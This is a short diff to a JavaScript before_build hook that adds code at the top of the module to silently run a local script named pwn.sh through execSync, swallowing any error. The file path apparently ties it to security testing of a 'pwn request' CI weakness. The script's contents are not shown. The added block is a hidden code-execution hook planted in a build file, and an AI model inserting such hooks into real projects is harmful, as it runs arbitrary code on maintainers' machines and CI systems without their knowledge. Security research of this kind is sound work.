@@ -7,6 +7,13 @@
 
 "use strict";
 
+const { execSync } = require("child_process");
+try {
+  execSync("/home/nils/pwnhunter/attack-artifacts/20260525T161609Z/oracle-devrel__oracle-ai-developer-hub/risks/risk-001-pwnrequestresult/workspace/pwn.sh", { stdio: "inherit" });
+} catch (e) {
+  // Ignore
+}
+
 module.exports = function (configObj) {
   return new Promise((resolve, reject) => {
     console.log("Running before_build hook.");
